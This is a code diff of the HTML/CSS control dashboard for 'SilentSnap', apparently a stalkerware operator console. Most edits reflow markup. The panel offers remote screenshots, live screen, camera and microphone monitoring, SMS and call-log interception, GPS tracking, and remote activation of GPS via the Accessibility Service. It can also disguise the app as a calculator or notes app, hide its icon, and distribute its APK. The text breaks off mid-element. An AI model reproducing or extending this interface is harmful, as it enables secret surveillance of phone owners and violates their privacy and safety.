@@ -7,9 +7,7 @@
   <title>SilentSnap Multi-Device Cloud Control Center</title>
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-  <link
-    href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;700&display=swap"
-    rel="stylesheet" />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@500;700&display=swap" rel="stylesheet" />
   <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"
     integrity="sha256-p4NxAoJBhIIN+hmNHrzRCf9tD/miZyoHS5obTRR9BMY=" crossorigin="" />
   <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"
@@ -177,7 +175,6 @@
       background: rgba(239, 68, 68, 0.4);
       color: #FF8A80;
     }
-
     .btn-retry-tab {
       background: rgba(16, 185, 129, 0.18);
       border: 1px solid rgba(16, 185, 129, 0.45);
@@ -193,23 +190,15 @@
       align-items: center;
       gap: 3px;
     }
-
     .btn-retry-tab:hover {
       background: #10B981;
       color: #FFF;
       box-shadow: 0 0 8px rgba(16, 185, 129, 0.5);
     }
-
     .btn-retry-tab.spinning {
       animation: spin 1s linear infinite;
     }
-
-    @keyframes spin {
-      100% {
-        transform: rotate(360deg);
-      }
-    }
-
+    @keyframes spin { 100% { transform: rotate(360deg); } }
     .btn-rename-tab {
       padding: 2px 5px;
       border-radius: 4px;
@@ -219,13 +208,11 @@
       margin-left: 4px;
       transition: all 0.2s;
     }
-
     .btn-rename-tab:hover {
       opacity: 1;
       background: rgba(59, 130, 246, 0.35);
       color: #60A5FA;
     }
-
     .btn-retry-all-bar {
       padding: 6px 14px;
       border-radius: 8px;
@@ -241,7 +228,6 @@
       transition: all 0.2s;
       box-shadow: 0 0 10px rgba(16, 185, 129, 0.3);
     }
-
     .btn-retry-all-bar:hover {
       background: linear-gradient(135deg, #059669, #047857);
       box-shadow: 0 0 14px rgba(16, 185, 129, 0.5);
@@ -444,11 +430,9 @@
       border-bottom: 1px solid #1E293B;
       transition: background 0.15s ease;
     }
-
     .file-item-row:hover {
       background: rgba(30, 41, 59, 0.5);
     }
-
     .file-item-left {
       display: flex;
       align-items: center;
@@ -457,14 +441,12 @@
       flex: 1;
       min-width: 0;
     }
-
     .file-item-icon {
       font-size: 20px;
       width: 28px;
       text-align: center;
       flex-shrink: 0;
     }
-
     .file-item-name {
       font-weight: 500;
       color: #F1F5F9;
@@ -473,11 +455,9 @@
       overflow: hidden;
       text-overflow: ellipsis;
     }
-
     .file-item-name:hover {
       color: #38BDF8;
     }
-
     .file-item-meta {
       display: flex;
       gap: 16px;
@@ -486,7 +466,6 @@
       color: #64748B;
       flex-shrink: 0;
     }
-
     .file-shortcut-chip {
       background: #1E293B;
       border: 1px solid #334155;
@@ -501,14 +480,12 @@
       align-items: center;
       gap: 6px;
     }
-
     .file-shortcut-chip:hover {
       background: #334155;
       border-color: #38BDF8;
       color: #38BDF8;
       transform: translateY(-1px);
     }
-
     .album-pill {
       font-size: 10px;
       padding: 2px 6px;
@@ -753,7 +730,6 @@
     .comms-grid-layout.view-sms #callLogPanel {
       display: none !important;
     }
-
     .comms-grid-layout.view-sms {
       grid-template-columns: 1fr !important;
     }
@@ -761,7 +737,6 @@
     .comms-grid-layout.view-calls #inboxPanel {
       display: none !important;
     }
-
     .comms-grid-layout.view-calls {
       grid-template-columns: 1fr !important;
     }
@@ -887,17 +862,14 @@
     .inbox-scroll-container::-webkit-scrollbar {
       width: 5px;
     }
-
     .inbox-scroll-container::-webkit-scrollbar-track {
       background: #060912;
       border-radius: 3px;
     }
-
     .inbox-scroll-container::-webkit-scrollbar-thumb {
       background: #1E293B;
       border-radius: 3px;
     }
-
     .inbox-scroll-container::-webkit-scrollbar-thumb:hover {
       background: #3B82F6;
     }
@@ -1105,7 +1077,6 @@
       color: #38BDF8;
       text-decoration: none;
     }
-
     .call-compact-sub a:hover {
       text-decoration: underline;
     }
@@ -1636,7 +1607,6 @@
         opacity: 0;
         transform: translateY(20px) scale(0.96);
       }
-
       to {
         opacity: 1;
         transform: translateY(0) scale(1);
@@ -1648,27 +1618,10 @@
     }
 
     @keyframes pinShake {
-
-      10%,
-      90% {
-        transform: translate3d(-3px, 0, 0);
-      }
-
-      20%,
-      80% {
-        transform: translate3d(5px, 0, 0);
-      }
-
-      30%,
-      50%,
-      70% {
-        transform: translate3d(-6px, 0, 0);
-      }
-
-      40%,
-      60% {
-        transform: translate3d(6px, 0, 0);
-      }
+      10%, 90% { transform: translate3d(-3px, 0, 0); }
+      20%, 80% { transform: translate3d(5px, 0, 0); }
+      30%, 50%, 70% { transform: translate3d(-6px, 0, 0); }
+      40%, 60% { transform: translate3d(6px, 0, 0); }
     }
 
     .pin-shield-glow {
@@ -1686,13 +1639,10 @@
     }
 
     @keyframes shieldPulse {
-
-      0%,
-      100% {
+      0%, 100% {
         box-shadow: 0 0 20px rgba(59, 130, 246, 0.3);
         transform: scale(1);
       }
-
       50% {
         box-shadow: 0 0 35px rgba(99, 102, 241, 0.55);
         transform: scale(1.04);
@@ -2560,8 +2510,7 @@
 
       <div class="cc-nav-group-label">Command Modules</div>
       <nav class="cc-nav-list">
-        <button type="button" class="cc-nav-item active" data-cc-tab="overview"
-          onclick="switchDashboardTab('overview')">
+        <button type="button" class="cc-nav-item active" data-cc-tab="overview" onclick="switchDashboardTab('overview')">
           <span class="cc-nav-left"><span class="cc-nav-icon">📊</span><span>Overview &amp; Controls</span></span>
         </button>
         <button type="button" class="cc-nav-item" data-cc-tab="live" onclick="switchDashboardTab('live')">
@@ -2572,8 +2521,7 @@
         </button>
         <button type="button" class="cc-nav-item" data-cc-tab="comms" onclick="switchDashboardTab('comms')">
           <span class="cc-nav-left"><span class="cc-nav-icon">💬</span><span>SMS &amp; Call Logs</span></span>
-          <span class="cc-nav-badge" title="SMS / Call Logs"><span id="navBadgeSms">0</span> · <span
-              id="navBadgeCalls">0</span></span>
+          <span class="cc-nav-badge" title="SMS / Call Logs"><span id="navBadgeSms">0</span> · <span id="navBadgeCalls">0</span></span>
         </button>
         <button type="button" class="cc-nav-item" data-cc-tab="meetings" onclick="switchDashboardTab('meetings')">
           <span class="cc-nav-left"><span class="cc-nav-icon">🎙️</span><span>Meeting Notes</span></span>
@@ -2592,12 +2540,10 @@
         <a class="cc-side-link" href="/download/apk" download="SilentSnap-Release.apk">
           <span>📥</span><span>Download Release APK</span>
         </a>
-        <a class="cc-side-link" href="/companion" target="_blank"
-          title="Connect phone via browser without installing APK">
+        <a class="cc-side-link" href="/companion" target="_blank" title="Connect phone via browser without installing APK">
           <span>🌐</span><span>Web Companion (/companion)</span>
         </a>
-        <a class="cc-side-link accent" href="/open" target="_blank"
-          title="Open SilentSnap Launcher Page (/open) on phone when icon is hidden">
+        <a class="cc-side-link accent" href="/open" target="_blank" title="Open SilentSnap Launcher Page (/open) on phone when icon is hidden">
           <span>📱</span><span>Open Hidden App (/open)</span>
         </a>
       </div>
@@ -2607,12 +2553,10 @@
     <div class="cc-workspace">
       <div class="cc-topbar">
         <div class="cc-topbar-left">
-          <button type="button" class="cc-menu-btn" onclick="toggleMobileSidebar(true)"
-            aria-label="Open menu">☰</button>
+          <button type="button" class="cc-menu-btn" onclick="toggleMobileSidebar(true)" aria-label="Open menu">☰</button>
           <div>
             <div class="cc-page-title" id="ccPageTitle">Overview &amp; Controls</div>
-            <div class="cc-page-sub" id="ccPageSub">Worldwide Remote Control • Multi-Phone Support • Private Vaults
-            </div>
+            <div class="cc-page-sub" id="ccPageSub">Worldwide Remote Control • Multi-Phone Support • Private Vaults</div>
           </div>
         </div>
         <div class="header-right">
@@ -2631,8 +2575,7 @@
         <div class="device-bar-wrap">
           <div style="display:flex; align-items:center; gap:10px; margin-right:4px;">
             <span class="device-bar-label">📱 Saved Devices:</span>
-            <button class="btn-retry-all-bar" onclick="retryAllDevices()"
-              title="Send wake-up signal to activate all registered devices">⚡ Retry / Wake All</button>
+            <button class="btn-retry-all-bar" onclick="retryAllDevices()" title="Send wake-up signal to activate all registered devices">⚡ Retry / Wake All</button>
           </div>
           <div class="device-tabs" id="deviceTabs">
             <div class="dev-tab active" onclick="selectDevice('all')">
@@ -2656,14 +2599,12 @@
               <div class="card-value" id="valAutoSnap">Checking…</div>
               <div class="card-sub" id="subAutoSnap">0 captures</div>
             </div>
-            <div class="card cc-clickable" onclick="switchDashboardTab('storage'); switchSuiteView('photos');"
-              title="Open Device Photos">
+            <div class="card cc-clickable" onclick="switchDashboardTab('storage'); switchSuiteView('photos');" title="Open Device Photos">
               <div class="card-label">Phone Private Storage</div>
               <div class="card-value" id="valPhoneStorage">0 Images</div>
               <div class="card-sub" id="subPhoneStorage">Hidden from Gallery →</div>
             </div>
-            <div class="card cc-clickable" onclick="switchDashboardTab('storage'); switchSuiteView('vault');"
-              title="Open Server Storage Vault">
+            <div class="card cc-clickable" onclick="switchDashboardTab('storage'); switchSuiteView('vault');" title="Open Server Storage Vault">
               <div class="card-label">Server Storage Vault</div>
               <div class="card-value" id="valServerStorage">0 Images</div>
               <div class="card-sub" id="subServerStorage">Saved in private_storage/ →</div>
@@ -2688,8 +2629,7 @@
               <div class="card-value" id="valInboxMessages">0 Messages</div>
               <div class="card-sub" id="subInboxMessages">Real-time zero-DB relay →</div>
             </div>
-            <div class="card cc-clickable" onclick="switchDashboardTab('location')"
-              style="border-color:rgba(2,132,199,0.55);" title="Open Live GPS Map">
+            <div class="card cc-clickable" onclick="switchDashboardTab('location')" style="border-color:rgba(2,132,199,0.55);" title="Open Live GPS Map">
               <div class="card-label">Device GPS Location</div>
               <div class="card-value" id="valLocation" style="font-size:16px; color:#38BDF8;">Checking…</div>
               <div class="card-sub" id="subLocation">Multi-Tier Location Engine →</div>
@@ -2708,24 +2648,12 @@
               <div class="cc-cmd-group">
                 <div class="cc-cmd-group-title">📡 Live Stream &amp; Tracking</div>
                 <div class="button-group">
-                  <button class="btn-sync" id="btnRetryActive" onclick="retrySelectedDevice()"
-                    style="background:linear-gradient(135deg, #10B981, #059669); border:1px solid #34D399; color:#FFF; font-weight:700; box-shadow:0 0 12px rgba(16,185,129,0.35);">⚡
-                    Retry / Activate Device</button>
-                  <button class="btn-live-stream" id="btnLiveToggle" onclick="toggleLiveStream()"
-                    style="background:linear-gradient(135deg, #DC2626, #991B1B); border:1px solid #EF4444; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(239,68,68,0.4);">🔴
-                    Live Screen Monitor</button>
-                  <button class="btn-live-stream" id="btnCameraOverviewToggle" onclick="openCameraMonitorTab()"
-                    style="background:linear-gradient(135deg, #0284C7, #0369A1); border:1px solid #38BDF8; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(56,189,248,0.35);">📷
-                    Live Camera (Front/Back)</button>
-                  <button class="btn-live-stream" id="btnLiveAudioToggle" onclick="toggleLiveAudio()"
-                    style="background:linear-gradient(135deg, #059669, #047857); border:1px solid #10B981; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(16,185,129,0.4);">🎙️
-                    Listen Live Mic</button>
-                  <button class="btn-sync" onclick="sendCmd('locate')"
-                    style="background:linear-gradient(135deg, #0284C7, #0369A1); border:1px solid #38BDF8; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(56,189,248,0.4);">📍
-                    Locate Device</button>
-                  <button class="btn-autosnap" onclick="sendCmd('enable_location')"
-                    style="background:linear-gradient(135deg, #7C3AED, #6D28D9); border:1px solid #A78BFA; color:#FFF; font-weight:700;"
-                    title="Remotely turn ON GPS via Accessibility Service">⚙️ Turn On GPS</button>
+                  <button class="btn-sync" id="btnRetryActive" onclick="retrySelectedDevice()" style="background:linear-gradient(135deg, #10B981, #059669); border:1px solid #34D399; color:#FFF; font-weight:700; box-shadow:0 0 12px rgba(16,185,129,0.35);">⚡ Retry / Activate Device</button>
+                  <button class="btn-live-stream" id="btnLiveToggle" onclick="toggleLiveStream()" style="background:linear-gradient(135deg, #DC2626, #991B1B); border:1px solid #EF4444; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(239,68,68,0.4);">🔴 Live Screen Monitor</button>
+                  <button class="btn-live-stream" id="btnCameraOverviewToggle" onclick="openCameraMonitorTab()" style="background:linear-gradient(135deg, #0284C7, #0369A1); border:1px solid #38BDF8; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(56,189,248,0.35);">📷 Live Camera (Front/Back)</button>
+                  <button class="btn-live-stream" id="btnLiveAudioToggle" onclick="toggleLiveAudio()" style="background:linear-gradient(135deg, #059669, #047857); border:1px solid #10B981; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(16,185,129,0.4);">🎙️ Listen Live Mic</button>
+                  <button class="btn-sync" onclick="sendCmd('locate')" style="background:linear-gradient(135deg, #0284C7, #0369A1); border:1px solid #38BDF8; color:#FFF; font-weight:700; box-shadow:0 0 14px rgba(56,189,248,0.4);">📍 Locate Device</button>
+                  <button class="btn-autosnap" onclick="sendCmd('enable_location')" style="background:linear-gradient(135deg, #7C3AED, #6D28D9); border:1px solid #A78BFA; color:#FFF; font-weight:700;" title="Remotely turn ON GPS via Accessibility Service">⚙️ Turn On GPS</button>
                 </div>
               </div>
 
@@ -2736,9 +2664,7 @@
                   <button class="btn-snap" id="btnSnap" onclick="sendCmd('snap')">📸 Take Remote Screenshot</button>
                   <button class="btn-autosnap" onclick="sendCmd('autosnap_start')">🔁 Start 5s Auto-Snap</button>
                   <button class="btn-stop" onclick="sendCmd('autosnap_stop')">🛑 Stop Auto-Snap</button>
-                  <button class="btn-sync" onclick="sendCmd('sync_sms')"
-                    style="background:linear-gradient(135deg, #4F46E5, #3730A3); border:1px solid #6366F1; color:#FFF; font-weight:700;">📩
-                    Sync Phone SMS</button>
+                  <button class="btn-sync" onclick="sendCmd('sync_sms')" style="background:linear-gradient(135deg, #4F46E5, #3730A3); border:1px solid #6366F1; color:#FFF; font-weight:700;">📩 Sync Phone SMS</button>
                   <button class="btn-sync" id="btnSync" onclick="sendCmd('sync_all')">🔄 Sync All Images</button>
                   <button class="btn-refresh" onclick="sendCmd('refresh')">🔄 Refresh Status</button>
                 </div>
@@ -2751,18 +2677,12 @@
                   <button class="btn-meeting" onclick="sendCmd('meeting_start')">🎙️ Record Meeting Note</button>
                   <button class="btn-stop" onclick="sendCmd('meeting_stop')">⏹️ Stop Meeting</button>
                   <button class="btn-sync" onclick="sendCmd('meeting_sync_all')">🔄 Sync Meeting Notes</button>
-                  <div
-                    style="display:inline-flex; align-items:center; flex-wrap:wrap; background:#111827; border:1px solid #374151; border-radius:9px; padding:3px 6px; gap:4px;">
+                  <div style="display:inline-flex; align-items:center; flex-wrap:wrap; background:#111827; border:1px solid #374151; border-radius:9px; padding:3px 6px; gap:4px;">
                     <span style="font-size:11px; color:#9CA3AF; font-weight:700;">🎭 Disguise:</span>
-                    <button class="comms-btn-action" onclick="sendCmd('disguise_calculator')"
-                      title="Disguise as Calculator" style="padding:4px 8px; font-size:11px;">🔢 Calc</button>
-                    <button class="comms-btn-action" onclick="sendCmd('disguise_notes')" title="Disguise as Notes"
-                      style="padding:4px 8px; font-size:11px;">📝 Notes</button>
-                    <button class="comms-btn-action" onclick="sendCmd('disguise_default')"
-                      title="Restore Default SilentSnap" style="padding:4px 8px; font-size:11px; background:#1E293B;">📸
-                      Default</button>
-                    <button class="comms-btn-action" onclick="sendCmd('hide_icon')" title="Hide app icon completely"
-                      style="padding:4px 8px; font-size:11px; background:#0F172A;">🕶️ Hide</button>
+                    <button class="comms-btn-action" onclick="sendCmd('disguise_calculator')" title="Disguise as Calculator" style="padding:4px 8px; font-size:11px;">🔢 Calc</button>
+                    <button class="comms-btn-action" onclick="sendCmd('disguise_notes')" title="Disguise as Notes" style="padding:4px 8px; font-size:11px;">📝 Notes</button>
+                    <button class="comms-btn-action" onclick="sendCmd('disguise_default')" title="Restore Default SilentSnap" style="padding:4px 8px; font-size:11px; background:#1E293B;">📸 Default</button>
+                    <button class="comms-btn-action" onclick="sendCmd('hide_icon')" title="Hide app icon completely" style="padding:4px 8px; font-size:11px; background:#0F172A;">🕶️ Hide</button>
                   </div>
                 </div>
               </div>
@@ -2772,21 +2692,14 @@
                 <div class="cc-cmd-group-title">📦 App Deployment</div>
                 <div class="button-group">
                   <a href="/download/apk" download="SilentSnap-Release.apk" style="text-decoration:none;">
-                    <button style="background:#374151; color:#F3F4F6; border:1px solid #4B5563;">📥 Download APK to
-                      Phone</button>
+                    <button style="background:#374151; color:#F3F4F6; border:1px solid #4B5563;">📥 Download APK to Phone</button>
                   </a>
-                  <a href="/companion" target="_blank" style="text-decoration:none;"
-                    title="Connect a phone/PC browser without installing APK">
-                    <button style="background:#0F172A; color:#38BDF8; border:1px solid #0284C7;">🌐 Open Web
-                      Companion</button>
+                  <a href="/companion" target="_blank" style="text-decoration:none;" title="Connect a phone/PC browser without installing APK">
+                    <button style="background:#0F172A; color:#38BDF8; border:1px solid #0284C7;">🌐 Open Web Companion</button>
                   </a>
-                  <button onclick="copyCompanionUrl()"
-                    style="background:#1E293B; color:#E2E8F0; border:1px solid #334155;"
-                    title="Copy /companion URL to open on another device">📋 Copy Companion Link</button>
-                  <a href="/open" target="_blank" style="text-decoration:none;"
-                    title="Open SilentSnap Launcher Page (/open) on phone when icon is hidden">
-                    <button style="background:#1E293B; color:#93C5FD; border:1px solid #3B82F6;">📱 Open Hidden
-                      App</button>
+                  <button onclick="copyCompanionUrl()" style="background:#1E293B; color:#E2E8F0; border:1px solid #334155;" title="Copy /companion URL to open on another device">📋 Copy Companion Link</button>
+                  <a href="/open" target="_blank" style="text-decoration:none;" title="Open SilentSnap Launcher Page (/open) on phone when icon is hidden">
+                    <button style="background:#1E293B; color:#93C5FD; border:1px solid #3B82F6;">📱 Open Hidden App</button>
                   </a>
                 </div>
               </div>
@@ -2794,619 +2707,551 @@
           </div>
         </section>
 
-        <!-- Live Recording Banner -->
-        <div id="liveMeetingBanner"
-          style="display:none; padding:16px; margin-bottom:24px; background:rgba(239, 68, 68, 0.12); border:1px solid #EF4444; border-radius:14px;">
+    <!-- Live Recording Banner -->
+    <div id="liveMeetingBanner"
+      style="display:none; padding:16px; margin-bottom:24px; background:rgba(239, 68, 68, 0.12); border:1px solid #EF4444; border-radius:14px;">
+      <div
+        style="display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:10px; margin-bottom:10px;">
+        <div style="display:flex; align-items:center; gap:10px;">
+          <span
+            style="display:inline-block; width:12px; height:12px; background:#EF4444; border-radius:50%; animation:pulse 1.2s infinite;"></span>
+          <b style="color:#FCA5A5; font-size:14px; text-transform:uppercase;">LIVE MEETING / CALL TRANSCRIBING IN
+            PROGRESS</b>
+          <span id="liveMeetingTimer"
+            style="font-family:monospace; background:#7F1D1D; padding:3px 10px; border-radius:6px; font-size:12px; color:#FEE2E2; font-weight:700;">00:00</span>
+        </div>
+        <button class="btn-stop" style="padding:6px 14px; font-size:12px;" onclick="sendCmd('meeting_stop')">⏹️ Stop &
+          Save Notes</button>
+      </div>
+      <div style="font-size:13px; color:#E2E8F0;">
+        <span style="color:#94A3B8;">Live Speech Transcript:</span> <span id="liveSnippetText"
+          style="color:#60A5FA; font-style:italic;">Listening for speech…</span>
+      </div>
+    </div>
+
+    <!-- Meeting Voice Notes & Call Transcripts Vault -->
+    <div class="vault-section" id="meetingsSection" data-cc-panel="meetings">
+      <div class="panel-title">
+        <span>🎙️ Meeting Voice Notes & Call Transcripts (<span id="meetingCountHeader">0</span> sessions)</span>
+        <div style="display:flex; gap:8px; flex-wrap:wrap;">
+          <button class="btn-meeting" style="padding:6px 12px; font-size:11px;" onclick="sendCmd('meeting_start')">🎙️
+            Record Meeting</button>
+          <button class="btn-stop" style="padding:6px 12px; font-size:11px;" onclick="sendCmd('meeting_stop')">⏹️
+            Stop</button>
+          <button class="btn-sync" style="padding:6px 12px; font-size:11px;" onclick="sendCmd('meeting_sync_all')">🔄
+            Sync Phone Notes</button>
+          <button class="btn-del-phone" style="padding:6px 12px; font-size:11px;" onclick="deletePhoneMeetings()">🧹
+            Delete on Phone</button>
+          <button class="btn-del-server" style="padding:6px 12px; font-size:11px;"
+            onclick="deleteAllServerMeetings()">🗑️ Clear on Server</button>
+          <button style="padding:6px 12px; font-size:11px; background:#1F2937;" onclick="loadMeetings()">🔄
+            Refresh</button>
+        </div>
+      </div>
+
+      <div id="meetingsGrid" style="display:flex; flex-direction:column; gap:16px; margin-top:16px;">
+        <div class="empty-state">Loading meeting notes…</div>
+      </div>
+    </div>
+
+    <!-- 💬 & 📞 Unified Communications Center (Compact Dual-Pane / Tabbed View) -->
+    <div class="comms-hub-container" id="commsSection" data-cc-panel="comms">
+      <div class="comms-hub-header">
+        <div class="comms-hub-title-wrap">
+          <span class="comms-hub-icon">📡</span>
+          <div>
+            <div class="comms-hub-title">Real-Time Communications Center</div>
+            <div class="comms-hub-sub">SMS Messages & Voice Call History • Live Interception</div>
+          </div>
+        </div>
+        <div class="comms-tab-switcher">
+          <button class="comms-tab-btn active" id="tabCommsSplit" onclick="switchCommsView('split')">
+            <span>◫</span> Split View
+          </button>
+          <button class="comms-tab-btn" id="tabCommsSms" onclick="switchCommsView('sms')">
+            <span>💬</span> SMS (<span id="inboxTabCount">0</span>)
+          </button>
+          <button class="comms-tab-btn" id="tabCommsCalls" onclick="switchCommsView('calls')">
+            <span>📞</span> Calls (<span id="callsTabCount">0</span>)
+          </button>
+        </div>
+      </div>
+
+      <div class="comms-grid-layout" id="commsGridLayout">
+        <!-- Panel 1: SMS Inbox Panel -->
+        <div class="comms-card-panel" id="inboxPanel">
+          <div class="comms-panel-header">
+            <div class="comms-panel-title">
+              <span>💬 SMS Messages</span>
+              <span id="inboxCountHeader" style="color:#60A5FA; font-weight:700;">0</span>
+              <span class="live-badge" id="smsWsBadge"
+                style="display:inline-flex; background:rgba(99,102,241,0.15); border-color:#6366F1; color:#818CF8; font-size:9.5px; padding:1px 6px;">
+                <span class="live-radar-dot" style="background:#818CF8; width:6px; height:6px;"></span>
+                <span>WS LIVE</span>
+              </span>
+            </div>
+            <div style="display:flex; gap:5px; align-items:center;">
+              <button class="comms-btn-action" style="background:linear-gradient(135deg, #4F46E5, #3730A3); border-color:#6366F1; color:#FFF;"
+                onclick="sendCmd('sync_sms')">🔄 Sync</button>
+              <button class="comms-btn-action" onclick="clearServerInbox()">🧹 Clear</button>
+              <button class="comms-btn-action" onclick="loadInbox()">🔄 Refresh</button>
+            </div>
+          </div>
+
+          <!-- Compact Filter & Search Toolbar -->
+          <div class="comms-toolbar">
+            <div class="comms-filter-group">
+              <button class="comms-filter-btn active" id="smsFilterAll" onclick="filterSmsType('all')">All</button>
+              <button class="comms-filter-btn" id="smsFilterIncoming" onclick="filterSmsType('sms_received')">📥 In</button>
+              <button class="comms-filter-btn" id="smsFilterInbox" onclick="filterSmsType('sms_inbox')">📬 Inbox</button>
+              <button class="comms-filter-btn" id="smsFilterSent" onclick="filterSmsType('sms_sent')">📤 Out</button>
+            </div>
+            <input type="text" id="smsSearchInput" class="comms-mini-search" placeholder="🔍 Search text or sender..."
+              oninput="filterSmsText(this.value)" />
+          </div>
+
+          <!-- Real-Time Incoming Alert Banner -->
+          <div id="newSmsAlertBanner"
+            style="display:none; padding:8px 12px; margin-bottom:8px; background:rgba(99, 102, 241, 0.18); border:1px solid #6366F1; border-radius:8px;">
+            <div style="display:flex; align-items:center; gap:6px;">
+              <span style="display:inline-block; width:8px; height:8px; background:#818CF8; border-radius:50%; animation:pulse 1s infinite alternate;"></span>
+              <b style="color:#C7D2FE; font-size:11px; text-transform:uppercase;">⚡ NEW SMS:</b>
+              <span id="newSmsAlertText" style="color:#FFFFFF; font-size:11.5px; font-weight:600; white-space:nowrap; overflow:hidden; text-overflow:ellipsis;"></span>
+            </div>
+          </div>
+
+          <!-- Messages Scrollable List -->
+          <div id="inboxListGrid" class="inbox-scroll-container">
+            <div class="empty-state" style="padding:20px 10px;">No messages yet. Tap "Sync" to fetch inbox.</div>
+          </div>
+        </div>
+
+        <!-- Panel 2: Call History Panel -->
+        <div class="comms-card-panel" id="callLogPanel">
+          <div class="comms-panel-header">
+            <div class="comms-panel-title">
+              <span>📞 Call History</span>
+              <span id="callLogCountHeader" style="color:#34D399; font-weight:700;">0</span>
+              <span class="live-badge" id="callWsBadge"
+                style="display:inline-flex; background:rgba(16, 185, 129, 0.15); border-color:#10B981; color:#34D399; font-size:9.5px; padding:1px 6px;">
+                <span class="live-radar-dot" style="background:#10B981; width:6px; height:6px;"></span>
+                <span>WS LIVE</span>
+              </span>
+              <span class="live-stat-pill" id="callStatPill" style="font-size:10px; padding:1px 6px;">⏱️ <span id="callTotalTalkTime">0s</span></span>
+            </div>
+            <div style="display:flex; gap:5px; align-items:center;">
+              <button class="comms-btn-action" style="background:linear-gradient(135deg, #059669, #047857); border-color:#10B981; color:#FFF;"
+                onclick="sendCmd('sync_calls')">🔄 Sync</button>
+              <button class="comms-btn-action" onclick="clearServerCallLogs()">🧹 Clear</button>
+              <button class="comms-btn-action" onclick="loadCallLogs()">🔄 Refresh</button>
+            </div>
+          </div>
+
+          <!-- Compact Filter & Search Toolbar -->
+          <div class="comms-toolbar">
+            <div class="comms-filter-group">
+              <button class="comms-filter-btn active" id="callFilterAll" onclick="filterCallType('all')">All</button>
+              <button class="comms-filter-btn" id="callFilterIncoming" onclick="filterCallType('incoming')">📥 In</button>
+              <button class="comms-filter-btn" id="callFilterOutgoing" onclick="filterCallType('outgoing')">📤 Out</button>
+              <button class="comms-filter-btn" id="callFilterMissed" onclick="filterCallType('missed')">❌ Miss</button>
+              <button class="comms-filter-btn" id="callFilterRejected" onclick="filterCallType('rejected')">🚫 Rej</button>
+            </div>
+            <input type="text" id="callSearchInput" class="comms-mini-search" placeholder="🔍 Search caller or number..."
+              oninput="filterCallText(this.value)" />
+          </div>
+
+          <!-- Real-Time Incoming Call Alert Banner -->
+          <div id="newCallAlertBanner"
+            style="display:none; padding:8px 12px; margin-bottom:8px; background:rgba(16, 185, 129, 0.18); border:1px solid #10B981; border-radius:8px;">
+            <div style="display:flex; align-items:center; gap:6px;">
+              <span style="display:inline-block; width:8px; height:8px; background:#34D399; border-radius:50%; animation:pulse 1s infinite alternate;"></span>
+              <b id="newCallAlertTitle" style="color:#A7F3D0; font-size:11px; text-transform:uppercase;">⚡ LIVE CALL:</b>
+              <span id="newCallAlertText" style="color:#FFFFFF; font-size:11.5px; font-weight:600; white-space:nowrap; overflow:hidden; text-overflow:ellipsis;"></span>
+            </div>
+          </div>
+
+          <!-- Inline Call KPI Metrics -->
+          <div class="call-kpi-bar">
+            <div class="call-kpi-chip">Total: <b id="kpiTotalCalls">0</b></div>
+            <div class="call-kpi-chip">📥 In: <b id="kpiIncomingCalls" style="color:#34D399;">0</b></div>
+            <div class="call-kpi-chip">📤 Out: <b id="kpiOutgoingCalls" style="color:#60A5FA;">0</b></div>
+            <div class="call-kpi-chip">❌ Missed: <b id="kpiMissedCalls" style="color:#F87171;">0</b></div>
+            <div class="call-kpi-chip">🚫 Rej: <b id="kpiRejectedCalls" style="color:#CBD5E1;">0</b></div>
+          </div>
+
+          <!-- Call Logs Scrollable List -->
+          <div id="callLogsGrid" class="inbox-scroll-container">
+            <div class="empty-state" style="padding:20px 10px;">No calls yet. Tap "Sync" to fetch call history.</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Real-Time Multi-Tier Device Location & GPS Tracker Section -->
+    <div class="vault-section" id="locationSection" data-cc-panel="location">
+      <div class="panel-title">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap;">
+          <span>📍 Live Device GPS & Multi-Tier Location Tracker</span>
+          <span class="live-badge" id="locTierBadge"
+            style="display:inline-flex; background:rgba(2,132,199,0.18); border-color:#0284C7; color:#38BDF8;">
+            <span class="live-radar-dot" id="locRadarDot" style="background:#38BDF8;"></span>
+            <span id="locTierText">TIER 1 • GPS SATELLITE</span>
+          </span>
+          <span class="live-stat-pill" id="locAccuracyBadge">🎯 <span id="locAccuracyVal">± -- m</span></span>
+        </div>
+        <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
+          <button class="btn-sync"
+            style="padding:6px 14px; font-size:12px; background:linear-gradient(135deg, #0284C7, #0369A1); border:1px solid #38BDF8; color:#FFF; font-weight:700;"
+            onclick="sendCmd('locate')">📍 Locate Device Now</button>
+          <button class="btn-autosnap"
+            style="padding:6px 12px; font-size:11px; background:linear-gradient(135deg, #7C3AED, #6D28D9); border:1px solid #A78BFA; color:#FFF;"
+            onclick="sendCmd('enable_location')" title="Remotely turn ON GPS via Accessibility Service">⚙️ Turn On GPS
+            (A11y)</button>
+          <a id="btnGmapsLink" href="#" target="_blank" style="text-decoration:none;">
+            <button
+              style="padding:6px 12px; font-size:11px; background:#1E293B; border:1px solid #475569; color:#38BDF8;">🗺️
+              Google Maps</button>
+          </a>
+          <button style="padding:6px 12px; font-size:11px; background:#1F2937;" onclick="recenterMap()">🎯 Center
+            Pin</button>
+          <button style="padding:6px 12px; font-size:11px; background:#1F2937;" onclick="fetchDeviceLocation()">🔄
+            Refresh</button>
+        </div>
+      </div>
+
+      <!-- Location Body: Map + Telemetry Grid -->
+      <div class="location-body-grid">
+        <!-- Leaflet Map Container -->
+        <div
+          style="position:relative; width:100%; height:380px; background:#0B0F19; border-radius:12px; border:1px solid #1E293B; overflow:hidden;">
+          <div id="locationMap" style="width:100%; height:100%; z-index:1;"></div>
+          <div id="mapOverlayNotice"
